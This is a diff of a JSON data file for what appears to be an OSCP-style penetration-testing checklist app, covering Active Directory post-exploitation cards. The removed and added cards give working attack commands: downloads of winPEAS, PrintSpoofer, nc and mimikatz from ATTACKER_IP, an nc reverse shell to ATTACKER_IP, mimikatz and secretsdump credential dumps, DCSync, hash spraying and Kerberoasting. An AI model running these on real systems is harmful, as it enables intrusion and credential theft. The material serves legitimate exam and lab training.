-    "when": "Found a hash or an encrypted file you cannot use yet - crack it on Kali while you work the privesc checklist, and come back when it breaks."
-   }
-  ],
-  "seeAlso": [
-   {
-    "id": "v3-sa-35",
-    "label": "Password hunting & credential reuse"
-   },
-   {
-    "id": "v3-sa-postlinux",
-    "label": "Linux post-exploit after root"
-   }
-  ],
-  "tools": [
-   "grep",
-   "find",
-   "mysql",
-   "nxc"
-  ]
- },
- {
   "id": "v3-sa-postlinux",
-  "phase": "Standalone: Loot & State (Linux)",
+  "phase": "Standalone: Loot & Proof (Linux)",
   "title": "Linux post-exploit — flag, dump, loot, spray, move on",
   "description": "After root on a Linux box: flag first, then every credential store only root can read, then what the host reaches, then every secret goes across the set before you start the next box. Work the low-priv card first if you came in as a user.",
   "commands": [
@@ -17834,7 +18143,7 @@
  },
  {
   "id": "v3-sa-retriage",
-  "phase": "Standalone: Loot & State (Linux)",
+  "phase": "Standalone: Loot & Proof (Linux)",
   "title": "Re-run triage with your new access",
   "description": "Root or SYSTEM changes what you can reach. Before moving on, go back to Triage & decide with the creds, files and networks you now have - the standalone twin of AD step 16.",
   "commands": [
@@ -18428,7 +18737,7 @@
     "why": "no door: the services on this host"
    },
    {
-    "id": "v4-ad-14-proof",
+    "id": "v3-sa-43",
     "title": "Capture this host's proof before moving on",
     "why": "local.txt and proof.txt, the flag checklist"
    }
@@ -18439,79 +18748,6 @@
    "impacket-psexec"
   ],
   "step": 6
- },
- {
-  "id": "v4-ad-14-proof",
-  "phase": "AD Set: 1 Breach",
-  "step": 7,
-  "title": "Capture this host's proof before moving on",
-  "description": "Each machine in the AD set carries its own points (10 / 10 / 20). Take local.txt and proof.txt on THIS host now - screenshot with IP, submit in the control panel - before you pivot or move laterally. Batching proofs at the end risks a lost session and a lost score.",
-  "commands": [
-   {
-    "cmd": "type C:\\Users\\<user>\\Desktop\\local.txt & whoami & hostname & ipconfig",
-    "explanation": "The low-priv flag for this host, with identity and IP in frame"
-   },
-   {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig",
-    "explanation": "The admin/SYSTEM flag once local admin is achieved (step 14)"
-   },
-   {
-    "cmd": "dir /s /b C:\\*local.txt C:\\*proof.txt 2>nul",
-    "explanation": "If either is not where expected, find it"
-   }
-  ],
-  "links": [
-   {
-    "label": "OSCP+ Exam Guide - proofs & screenshots",
-    "url": "https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide"
-   }
-  ],
-  "tools": [],
-  "guides": [
-   {
-    "label": "OSCP+ Exam Guide",
-    "url": "https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide"
-   }
-  ],
-  "kind": "check",
-  "scope": "host",
-  "objective": "Bank this host's points the moment you hold the required access, before any lateral move.",
-  "env": "windows",
-  "prereqs": [
-   {
-    "text": "An interactive shell on this AD host",
-    "need": "shell"
-   }
-  ],
-  "expected": "Two 32-hex strings (local.txt at user level, proof.txt only as Administrator/SYSTEM), each in a frame with whoami, hostname and the IP.",
-  "interpretation": "Full points on a Windows host need a shell as SYSTEM, Administrator, or a user with admin privileges - a Medium-integrity admin shell is usually accepted but read proof.txt from an elevated context if you can. Submit both flags in the panel as you go; the panel gives no feedback. If you only have local.txt here, that is still 10 pts - record it, mark review, and continue the chain; do not sit on an unsubmitted flag. v3-ad-16 at the end is the final sweep, not the first time you capture.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "Both flags this host carries read from an interactive shell with the IP in frame and submitted. Record it in Evidence, then: dump this host before you pivot."
-   },
-   {
-    "set": "done_none",
-    "when": "This host carries no flag you can reach yet - note which one is missing and keep the host in your list. COMPLETE for now."
-   },
-   {
-    "set": "review",
-    "when": "proof.txt is there but you are not local admin yet. Come back after escalating on this host; local.txt still scores on its own."
-   }
-  ],
-  "seeAlso": [
-   {
-    "id": "v3-ad-16",
-    "title": "AD set proof capture - ALL machines",
-    "why": "The end-of-chain sweep that confirms nothing was missed"
-   },
-   {
-    "id": "v3-exam-3",
-    "title": "Proof & Screenshot Requirements",
-    "why": "Grader rules"
-   }
-  ],
-  "priority": 7
  },
  {
   "id": "v3-ade-1",
@@ -18615,304 +18851,8 @@
   "seeAlso": null
  },
  {
-  "id": "v4-ad-state",
-  "phase": "AD Set: 3 Loot & State",
-  "priority": 1,
-  "kind": "check",
-  "env": "either",
-  "workflow": true,
-  "title": "Which state am I in? - pick your access, get the commands for it",
-  "description": "Pick the access you have on this box and the card shows only what to run at that level: flag, loot, escalate, dump, spray. Not sure? Pick that first - three checks tell you which level you are at.",
-  "objective": "Name the state you are in on this host - local user, domain user, local admin, or domain admin - and go to the card for that state.",
-  "commands": [
-   {
-    "cmd": "whoami /all",
-    "section": "CHECK",
-    "route": "Not sure",
-    "explanation": "On the box. Mandatory Label: Medium = user (or admin held back by UAC), High = elevated admin, System = SYSTEM. Groups: BUILTIN\\Administrators = local admin, Domain Admins = domain admin"
-   },
-   {
-    "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>'",
-    "section": "CHECK",
-    "route": "Not sure",
-    "explanation": "[KALI] [+] alone = valid domain user. (Pwn3d!) = local admin on this box"
-   },
-   {
-    "cmd": "net rpc group members 'Domain Admins' -U '<DOMAIN>/<USER>%<PASS>' -S $DC_IP",
-    "section": "CHECK",
-    "route": "Not sure",
-    "explanation": "[KALI] Your user in the list = domain admin. Asked from Kali because net group /domain from an evil-winrm shell fails with 'System error 5' (the credential does not hop to the DC)"
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' --local-auth",
-    "section": "CHECK",
-    "route": "Not sure",
-    "fallback": true,
-    "useWhen": "the domain login fails - it may be a local account",
-    "explanation": "[KALI] Same check as a local account. (Pwn3d!) here = local admin with a local account"
-   },
-   {
-    "cmd": "type %USERPROFILE%\\Desktop\\local.txt & whoami & hostname & ipconfig | findstr IPv4",
-    "section": "FLAG",
-    "route": "Low-priv user",
-    "explanation": "local.txt, in one screenshot with user, host and IP. Take it before you try to escalate",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "type $env:USERPROFILE\\Desktop\\local.txt; whoami; hostname; ipconfig | findstr IPv4",
-    "section": "FLAG",
-    "route": "Low-priv user",
-    "explanation": "local.txt, in one screenshot with user, host and IP. Take it before you try to escalate",
-    "shell": "ps"
-   },
-   {
-    "cmd": "cmdkey /list & dir /s /b C:\\Users\\*.txt C:\\Users\\*.kdbx C:\\Users\\*.config C:\\Users\\*.ps1 2>nul | findstr /v AppData",
-    "section": "LOOT",
-    "route": "Low-priv user",
-    "explanation": "Saved credentials and files a user can read - passwords in notes, KeePass databases, scripts",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "cmdkey /list; Get-ChildItem C:\\Users -Recurse -Include *.txt,*.kdbx,*.config,*.ps1 -ErrorAction SilentlyContinue | Where-Object FullName -notmatch AppData | Select-Object -ExpandProperty FullName",
-    "section": "LOOT",
-    "route": "Low-priv user",
-    "explanation": "Saved credentials and files a user can read - passwords in notes, KeePass databases, scripts",
-    "shell": "ps"
-   },
-   {
-    "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerb.txt",
-    "section": "LOOT",
-    "route": "Low-priv user",
-    "explanation": "[KALI] A domain user can Kerberoast. Crack with hashcat -m 13100 kerb.txt /usr/share/wordlists/rockyou.txt"
-   },
-   {
-    "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip",
-    "section": "LOOT",
-    "route": "Low-priv user",
-    "explanation": "[KALI] Map who can reach what before you grind privesc here - this user may already be admin somewhere else"
-   },
-   {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/winPEASx64.exe C:\\Windows\\Temp\\wp.exe && C:\\Windows\\Temp\\wp.exe quiet",
-    "section": "ESCALATE",
-    "route": "Low-priv user",
-    "explanation": "Serve ~/evil first (cd ~/evil && sudo python3 -m http.server 80). Read the output with the winPEAS reading card",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "iwr http://ATTACKER_IP/winPEASx64.exe -OutFile C:\\Windows\\Temp\\wp.exe; C:\\Windows\\Temp\\wp.exe quiet",
-    "section": "ESCALATE",
-    "route": "Low-priv user",
-    "explanation": "Serve ~/evil first (cd ~/evil && sudo python3 -m http.server 80). Read the output with the winPEAS reading card",
-    "shell": "ps"
-   },
-   {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/PrintSpoofer64.exe C:\\Windows\\Temp\\ps.exe && certutil -urlcache -f http://ATTACKER_IP/nc.exe C:\\Windows\\Temp\\nc.exe && C:\\Windows\\Temp\\ps.exe -c \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
-    "section": "ESCALATE",
-    "route": "Low-priv user",
-    "fallback": true,
-    "useWhen": "whoami /priv shows SeImpersonatePrivilege",
-    "explanation": "Potato straight to SYSTEM with nc -lvnp 443 waiting on Kali. Full chain and GodPotato on the Potato card",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "iwr http://ATTACKER_IP/PrintSpoofer64.exe -OutFile C:\\Windows\\Temp\\ps.exe; iwr http://ATTACKER_IP/nc.exe -OutFile C:\\Windows\\Temp\\nc.exe; C:\\Windows\\Temp\\ps.exe -c \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
-    "section": "ESCALATE",
-    "route": "Low-priv user",
-    "fallback": true,
-    "useWhen": "whoami /priv shows SeImpersonatePrivilege",
-    "explanation": "Potato straight to SYSTEM with nc -lvnp 443 waiting on Kali. Full chain and GodPotato on the Potato card",
-    "shell": "ps"
-   },
-   {
-    "cmd": "impacket-psexec '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
-    "section": "SHELL",
-    "route": "Local admin",
-    "explanation": "[KALI] Local admin over SMB gives you a SYSTEM shell - no UAC in the way"
-   },
-   {
-    "cmd": "impacket-wmiexec '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
-    "section": "SHELL",
-    "route": "Local admin",
-    "fallback": true,
-    "useWhen": "psexec is caught by AV or service creation is blocked",
-    "explanation": "[KALI] Runs as your admin user instead of SYSTEM, but writes no service"
-   },
-   {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig | findstr IPv4",
-    "section": "FLAG",
-    "route": "Local admin",
-    "explanation": "proof.txt from that shell, one screenshot with user, host and IP",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt; whoami; hostname; ipconfig | findstr IPv4",
-    "section": "FLAG",
-    "route": "Local admin",
-    "explanation": "proof.txt from that shell, one screenshot with user, host and IP",
-    "shell": "ps"
-   },
-   {
-    "cmd": "impacket-secretsdump '<DOMAIN>'/'<USER>':'<PASS>'@$IP",
-    "section": "DUMP",
-    "route": "Local admin",
-    "explanation": "[KALI] SAM, LSA secrets and cached domain logons in one go. Every hash goes into Loot"
-   },
-   {
-    "cmd": "nxc smb $ALL_IPS -u Administrator -H '<NTHASH>' --local-auth --continue-on-success",
-    "section": "SPRAY",
-    "route": "Local admin",
-    "explanation": "[KALI] The local Administrator hash is often the same on every box in the set"
-   },
-   {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig | findstr IPv4",
-    "section": "FLAG",
-    "route": "SYSTEM",
-    "explanation": "proof.txt, one screenshot with user, host and IP",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "type C:\\Users\\Administrator\\Desktop\\proof.txt; whoami; hostname; ipconfig | findstr IPv4",
-    "section": "FLAG",
-    "route": "SYSTEM",
-    "explanation": "proof.txt, one screenshot with user, host and IP",
-    "shell": "ps"
-   },
-   {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP/mimikatz.exe C:\\Windows\\Temp\\mk.exe",
-    "section": "DUMP",
-    "route": "SYSTEM",
-    "explanation": "Pull mimikatz from your ~/evil server",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "iwr http://ATTACKER_IP/mimikatz.exe -OutFile C:\\Windows\\Temp\\mk.exe",
-    "section": "DUMP",
-    "route": "SYSTEM",
-    "explanation": "Pull mimikatz from your ~/evil server",
-    "shell": "ps"
-   },
-   {
-    "cmd": "C:\\Windows\\Temp\\mk.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"lsadump::sam\" \"lsadump::secrets\" \"exit\"",
-    "section": "DUMP",
-    "route": "SYSTEM",
-    "explanation": "Logged-on users' hashes and cleartext, the SAM, LSA secrets. Domain users logged on here are the prize"
-   },
-   {
-    "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam & reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys & reg save HKLM\\SECURITY C:\\Windows\\Temp\\sec",
-    "section": "DUMP",
-    "route": "SYSTEM",
-    "fallback": true,
-    "useWhen": "mimikatz is deleted by AV the moment it lands",
-    "explanation": "Save the hives instead, download them, then on Kali: impacket-secretsdump -sam sam -system sys -security sec LOCAL",
-    "shell": "cmd"
-   },
-   {
-    "cmd": "reg save HKLM\\SAM C:\\Windows\\Temp\\sam; reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys; reg save HKLM\\SECURITY C:\\Windows\\Temp\\sec",
-    "section": "DUMP",
-    "route": "SYSTEM",
-    "fallback": true,
-    "useWhen": "mimikatz is deleted by AV the moment it lands",
-    "explanation": "Save the hives instead, pull them with evil-winrm: download C:/Windows/Temp/sam (same for sys, sec), then on Kali: impacket-secretsdump -sam sam -system sys -security sec LOCAL",
-    "shell": "ps"
-   },
-   {
-    "cmd": "nxc smb $ALL_IPS -u '<USER>' -H '<NTHASH>' -d '<DOMAIN>' --continue-on-success",
-    "section": "SPRAY",
-    "route": "SYSTEM",
-    "explanation": "[KALI] Every domain hash you dumped, across the set and at the DC"
-   },
-   {
-    "cmd": "impacket-secretsdump '<DOMAIN>'/'<USER>':'<PASS>'@$DC_IP -just-dc-ntlm",
-    "section": "DUMP",
-    "route": "Domain admin",
-    "explanation": "[KALI] DCSync: every domain hash from the DC, no shell needed"
-   },
-   {
-    "cmd": "nxc smb $DC_IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --ntds",
-    "section": "DUMP",
-    "route": "Domain admin",
-    "fallback": true,
-    "useWhen": "secretsdump's DCSync is refused",
-    "explanation": "[KALI] Pulls NTDS through a shadow copy instead"
-   },
-   {
-    "cmd": "impacket-psexec '<DOMAIN>'/'<USER>':'<PASS>'@$DC_IP",
-    "section": "FLAG",
-    "route": "Domain admin",
-    "explanation": "[KALI] SYSTEM shell on the DC, then: type C:\\Users\\Administrator\\Desktop\\proof.txt & whoami & hostname & ipconfig - 20 points"
-   }
-  ],
-  "expected": "whoami /all names the account with its machine or domain prefix, lists its groups with the integrity label, and lists its privileges. nxc prints [+] for a valid login and appends (Pwn3d!) when the account is a local admin on that host.",
-  "interpretation": "Four states and one next card each.\n\nLOCAL USER (BOX\\\\name, no Administrators, no (Pwn3d!)): the box is the only thing this account reaches. Loot what a user can read, then Windows Privilege Escalation. Card: low-privilege user.\n\nDOMAIN USER (DOMAIN\\\\name, [+] without Pwn3d!): the account reaches the whole domain even if it reaches nothing more on this box. Kerberoast, BloodHound and the spray come first, privesc on this host second. Card: low-privilege user, domain half.\n\nLOCAL ADMIN (Pwn3d!, or Administrators at High integrity): SYSTEM shell, flag, dump every store, spray every hash. Card: local admin.\n\nDOMAIN ADMIN (the account, or a hash you dumped, is in Domain Admins or works on the DC): stop looting this box. Card: domain takeover.\n\nMedium-integrity admin: you ARE admin and still cannot read the SAM. That is UAC, not a missing privilege - psexec from Kali with the same credential gives SYSTEM straight away, or fodhelper on the box.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "Low-privilege user, local or domain - record it in Evidence and go to the low-privilege card.",
-    "next": "v4-ad-lowpriv"
-   },
-   {
-    "set": "done_find",
-    "when": "Local admin on this host - record it and go to the local admin card: SYSTEM, flag, dump, spray.",
-    "next": "v3-sa-postwin"
-   },
-   {
-    "set": "done_find",
-    "when": "Domain admin, or a credential that works on the DC - record it and go straight to domain takeover.",
-    "next": "v4-ad-takeover"
-   },
-   {
-    "set": "done_none",
-    "when": "The credential does not authenticate to this host at all - COMPLETE here; check the account on the other hosts with the spray loop.",
-    "next": "v3-ad-newcred-loop"
-   },
-   {
-    "set": "working",
-    "when": "Still working through it. Stay on this until it resolves one way or the other."
-   },
-   {
-    "set": "blocked",
-    "when": "Something is missing - note what it is, and come back when you have it."
-   }
-  ],
-  "seeAlso": [
-   {
-    "id": "v4-ad-lowpriv",
-    "title": "Low-privilege user — loot what you can, then escalate",
-    "why": "local or domain user"
-   },
-   {
-    "id": "v3-sa-postwin",
-    "title": "Local admin on this host — SYSTEM, flag, dump, spray",
-    "why": "local admin"
-   },
-   {
-    "id": "v4-ad-takeover",
-    "title": "Domain admin — take the domain and every proof",
-    "why": "domain admin"
-   }
-  ],
-  "tools": [
-   "netexec"
-  ],
-  "links": [],
-  "pickerLabel": "My access on this box is",
-  "pickerAll": "show every level",
-  "shells": [
-   {
-    "id": "ps",
-    "label": "PowerShell · evil-winrm"
-   },
-   {
-    "id": "cmd",
-    "label": "cmd · RDP / rev shell / psexec"
-   }
-  ]
- },
- {
   "id": "v3-sa-43",
-  "phase": "AD Set: 3 Loot & State",
+  "phase": "AD Set: 3 Loot & Proof",
   "title": "Capture proof flags - local.txt and proof.txt, one screenshot each",
   "description": "local.txt is the low-priv proof, proof.txt the admin/root proof. Capture each with the flag, whoami, hostname and the IP in ONE screenshot - no screenshot, no points. Tick the box in the Workbook (User / Root) the moment you have it; the score bar counts those.",
   "commands": [
@@ -19066,115 +19006,8 @@
   ]
  },
  {
-  "id": "v4-ad-lowpriv",
-  "phase": "AD Set: 3 Loot & State",
-  "priority": 3,
-  "kind": "check",
-  "env": "either",
-  "workflow": true,
-  "title": "Low-privilege user — loot what you can, then escalate",
-  "description": "A plain user, local or domain. Two halves: what a user can read on this box right now, and - for a DOMAIN user - what the account reaches across the domain before you spend time escalating here. A domain user's value is usually in the domain, not on this box.",
-  "objective": "Take everything a user can take from this host and, if the account is a domain account, from the domain, then escalate on this host with the leads that produced.",
-  "commands": [
-   {
-    "cmd": "cmd /c \"type %USERPROFILE%\\Desktop\\local.txt & whoami & hostname & ipconfig\"",
-    "explanation": "Step one: local.txt scores now, as a user. Screenshot with whoami, hostname and the IP in one frame. Wrapped in cmd /c so it runs from cmd and from an evil-winrm / PowerShell prompt"
-   },
-   {
-    "cmd": "cmd /c \"cmdkey /list & dir /s /b C:\\Users\\*.txt C:\\Users\\*.xml C:\\Users\\*.kdbx C:\\Users\\*.config C:\\Users\\*.ps1 2>nul | findstr /v AppData\"",
-    "explanation": "Step two: what a user can read. Saved credentials, notes, configs, KeePass files and scripts in every profile you can open. This is where the next account is written down. Wrapped in cmd /c so it runs from cmd and from an evil-winrm / PowerShell prompt"
-   },
-   {
-    "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerb.txt",
-    "explanation": "Step three, DOMAIN user only: Kerberoast every service account. Runs from Kali, needs nothing on the box. Crack with hashcat -m 13100"
-   },
-   {
-    "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip",
-    "explanation": "Step four, DOMAIN user only: collect as this user, Mark as Owned, Shortest Path from Owned Principals. The path to DA often starts at a plain user"
-   }
-  ],
-  "alternatives": [
-   {
-    "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
-    "explanation": "DOMAIN user: a user with no rights here can be local admin on the next host. Spray the account across the set before escalating anywhere"
-   },
-   {
-    "cmd": "nxc smb $DC_IP -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --shares -M spider_plus",
-    "explanation": "DOMAIN user: SYSVOL, NETLOGON and every share the account can read, indexed. Scripts and GPP files there hold passwords"
-   },
-   {
-    "cmd": "impacket-GetNPUsers '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -format hashcat",
-    "explanation": "DOMAIN user: AS-REP roast every account without pre-auth, now that you can list users. hashcat -m 18200"
-   },
-   {
-    "cmd": "whoami /priv",
-    "explanation": "SeImpersonatePrivilege (service accounts, IIS, MSSQL): PrintSpoofer or GodPotato gives SYSTEM in one command - go to Windows Privilege Escalation now",
-    "env": "windows"
-   },
-   {
-    "cmd": "powershell -ep bypass -c \"iwr http://<KALI_IP>/winPEASx64.exe -o C:\\\\Users\\\\Public\\\\wp.exe; C:\\\\Users\\\\Public\\\\wp.exe quiet\"",
-    "explanation": "Then escalate here: winPEAS as the user, read it against the Windows Privilege Escalation tab. Services, scheduled tasks, AlwaysInstallElevated, unquoted paths",
-    "env": "windows"
-   },
-   {
-    "cmd": "evil-winrm -i $IP -u '<USER>' -p '<PASS>'",
-    "explanation": "A proper shell for a user in Remote Management Users, with upload and download built in - better than a reverse shell for the loot steps above"
-   }
-  ],
-  "expected": "local.txt prints as the user. cmdkey lists stored targets or says none. GetUserSPNs prints one $krb5tgs$ line per service account, or 'No entries found'. bloodhound-python writes a zip of JSON files. The spray prints [+] per host the account is valid on, (Pwn3d!) where it is admin.",
-  "interpretation": "Order matters by what the account IS. A LOCAL user has one host: flag, read what you can, then privesc on that host - nothing else exists for it. A DOMAIN user has the whole set: before escalating here, Kerberoast, roast, spray and collect, because the fastest route to admin on this box is often a different account that is already admin, and the fastest route to the DC is often not through this box at all. Then come back and escalate here with winPEAS and the privesc tab, and when you are admin, the local admin card takes over.",
-  "decision": [
-   {
-    "set": "done_find",
-    "when": "A Kerberoast hash cracked, a stored credential found, or the spray hit another host - record it in Evidence and run the new-credential loop.",
-    "next": "v3-ad-newcred-loop"
-   },
-   {
-    "set": "done_find",
-    "when": "Nothing new from the user half, but a privesc lead (SeImpersonate, a service, a task) - record it and go to Windows Privilege Escalation.",
-    "next": "v3-wpe-0"
-   },
-   {
-    "set": "done_none",
-    "when": "local.txt taken, nothing readable, no roastable accounts, no spray hits and no privesc lead - COMPLETE; this box waits for a credential from elsewhere."
-   },
-   {
-    "set": "working",
-    "when": "Still working through it. Stay on this until it resolves one way or the other."
-   },
-   {
-    "set": "blocked",
-    "when": "Something is missing - note what it is, and come back when you have it."
-   }
-  ],
-  "seeAlso": [
-   {
-    "id": "v4-ad-state",
-    "title": "Which state am I in?",
-    "why": "back to the gauge"
-   },
-   {
-    "id": "v3-sa-postwin",
-    "title": "Local admin on this host",
-    "why": "once you are admin here"
-   },
-   {
-    "id": "v3-ad-3",
-    "title": "Kerberoasting",
-    "why": "the full Kerberoast card"
-   }
-  ],
-  "tools": [
-   "impacket-GetUserSPNs",
-   "bloodhound-python",
-   "netexec",
-   "evil-winrm"
-  ],
-  "links": []
- },
- {
   "id": "v3-sa-postwin",
-  "phase": "AD Set: 3 Loot & State",
+  "phase": "AD Set: 3 Loot & Proof",
   "title": "Local admin on this host — SYSTEM, flag, dump, spray",
   "description": "On the AD set you arrive with a credential, not a shell. Shell, flag, dump every store, then every hash goes across the set and at the DC before you touch the next box. A domain user is DOMAIN/user; the ./ form is for LOCAL accounts only.",
   "commands": [
@@ -19330,6 +19163,284 @@
   ],
   "workflow": true,
   "priority": 4
+ },
+ {
+  "id": "v3-ad-6b",
+  "phase": "AD Set: 3 Loot & Proof",
+  "title": "Credential dumping from compromised hosts",
+  "description": "Once you have admin on ANY AD machine, dump everything. SAM for local hashes, LSA for service account creds, cached domain creds.",
+  "commands": [
+   {
+    "cmd": "impacket-secretsdump domain.local/user:password@$IP",
+    "explanation": "One command for all three stores: SAM hashes, cached domain credentials and LSA secrets. Start here and only narrow if it fails",
+    "note": "Credentials dumped here are LOCAL to this host. Spray them with --local-auth as well as domain auth — password reuse across local Administrator accounts is a common lateral path, and a plain domain spray silently misses it."
+   },
+   {
+    "cmd": "nxc smb $IP -u '<USER>' -p '<PASS>' -M lsassy",
+    "explanation": "Dumps and parses LSASS remotely with no binary written to the target - the quietest of these options"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "mimikatz",
+    "url": "https://github.com/gentilkiwi/mimikatz"
+   },
+   {
+    "label": "pypykatz",
+    "url": "https://github.com/skelsec/pypykatz"
+   },
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   },
+   {
+    "label": "LaZagne",
+    "url": "https://github.com/AlessandroZ/LaZagne"
+   }
+  ],
+  "kind": "check",
+  "objective": "Convert admin access on one host into every credential that host stores, so the next host becomes reachable.",
+  "env": "either",
+  "prereqs": [
+   {
+    "text": "Local admin or SYSTEM on the target. Every command on this card fails without it",
+    "need": "root"
+   },
+   {
+    "text": "A working credential for that admin account",
+    "need": "cred"
+   },
+   {
+    "text": "A chosen host - this is a host action, so $IP rather than $DC_IP",
+    "need": "target"
+   }
+  ],
+  "expected": "secretsdump prints its sections in order: local SAM hashes as user:rid:lm:nt, then cached domain logon information as $DCC2$ lines, then LSA secrets including DPAPI keys and any stored service account credential. Without admin rights the run stops at STATUS_ACCESS_DENIED and prints nothing else.",
+  "interpretation": "Three kinds of output with three different uses, and conflating them costs hours. A 32-hex SAM NT hash can be passed directly at other hosts. An LSA secret is occasionally a cleartext service account password, which is the single best thing this card can give you. The $DCC2$ cached domain credentials cannot be passed or relayed at all - they are only crackable, slowly, and on the exam they are almost never worth the GPU time, so do not queue them up and wait. Everything here requires local admin on the target: without it the run ends at STATUS_ACCESS_DENIED, which is a rights answer rather than a reason to try the next tool in the list. Remote dumping creates a service and reads the registry over SMB, so it is noisy and can be flagged, and a run that dies partway still leaves you whatever sections completed. Note what is absent: none of these commands read LSASS, so they will not give you a logged-on user's plaintext or in-memory tickets - that is the mimikatz route on the post-exploitation card, and it is the one AV actually fights you over. Every hash and password that falls out of this goes straight back through the new-credential loop.\n\nTry the lsassy module before dropping mimikatz. It needs local admin, writes nothing to disk, and parses the dump for you, which removes the step where an AV product eats your binary. Note it is a remote module: a SYSTEM shell is not enough on its own, the account you authenticate with has to be a local administrator.",
+  "decision": [
+   {
+    "set": "done_find",
+    "when": "Hashes or a cleartext credential recovered - spray each one and re-query the graph. Record it in Evidence."
+   },
+   {
+    "set": "done_none",
+    "when": "Dump completed and the host holds only built-in accounts with nothing reusable - a real result, record it and move on."
+   },
+   {
+    "set": "review",
+    "when": "Dump partial, or sections missing because the run died - re-run, or use the hive route, before treating the host as empty."
+   },
+   {
+    "set": "blocked",
+    "when": "STATUS_ACCESS_DENIED - you do not have local admin on this host. Escalate first; no other tool here will do better. Note what is missing, and come back when you have it."
+   }
+  ],
+  "alternatives": [
+   {
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local --sam",
+    "explanation": "SAM only, through NetExec - local account NT hashes"
+   },
+   {
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local --lsa",
+    "explanation": "LSA secrets only. This is where a service account's cleartext password turns up when one is stored"
+   },
+   {
+    "cmd": "reg save HKLM\\SAM sam.bak && reg save HKLM\\SYSTEM sys.bak && reg save HKLM\\SECURITY sec.bak",
+    "explanation": "[WIN] Save the hives on the target itself, for when remote dumping is blocked",
+    "note": "Needs an elevated shell on the host; the SAM and SECURITY hives cannot be read otherwise. Exfiltrate all three .bak files, then extract on Kali."
+   },
+   {
+    "cmd": "impacket-secretsdump -sam sam.bak -system sys.bak -security sec.bak LOCAL",
+    "explanation": "Extract every hash from the saved hives, entirely offline on Kali"
+   }
+  ],
+  "priority": 5,
+  "seeAlso": null
+ },
+ {
+  "id": "v3-adx-6",
+  "phase": "AD Set: 3 Loot & Proof",
+  "title": "LSASS credential dump methods",
+  "description": "Multiple ways to dump credentials from LSASS process memory. Try these on every compromised Windows host — cached domain creds, NTLM hashes, and Kerberos tickets.",
+  "commands": [
+   {
+    "cmd": "nxc smb $IP -u user -p 'password' -d domain.local --lsa",
+    "explanation": "Remote LSA secrets dump over SMB: service account passwords, autologon credentials and cached domain logons, without dropping anything on the host"
+   },
+   {
+    "cmd": "impacket-secretsdump domain.local/user:password@$IP",
+    "explanation": "The fuller remote dump — local SAM, LSA secrets and cached domain credentials in one go. The usual first move once you have admin on a host"
+   }
+  ],
+  "links": [
+   {
+    "label": "HackTricks – AD Methodology",
+    "url": "https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html"
+   },
+   {
+    "label": "The Hacker Recipes",
+    "url": "https://www.thehacker.recipes/ad/"
+   }
+  ],
+  "tools": [
+   {
+    "label": "mimikatz",
+    "url": "https://github.com/gentilkiwi/mimikatz"
+   },
+   {
+    "label": "pypykatz",
+    "url": "https://github.com/skelsec/pypykatz"
+   },
+   {
+    "label": "Impacket",
+    "url": "https://github.com/fortra/impacket"
+   }
+  ],
+  "kind": "check",
+  "objective": "Harvest the credentials cached on a Windows host you already own — NT hashes, service account passwords and Kerberos tickets — to find the account that moves you onward.",
+  "env": "either",
+  "prereqs": [
+   {
+    "text": "Local administrator or SYSTEM on the target host",
+    "need": "root"
+   },
+   {
+    "text": "A credential or hash that grants that access, for the remote methods",
+    "need": "cred"
+   },
+   {
+    "text": "Host-specific: these target $IP, the machine you own, not the domain",
+    "need": "target"
+   }
+  ],
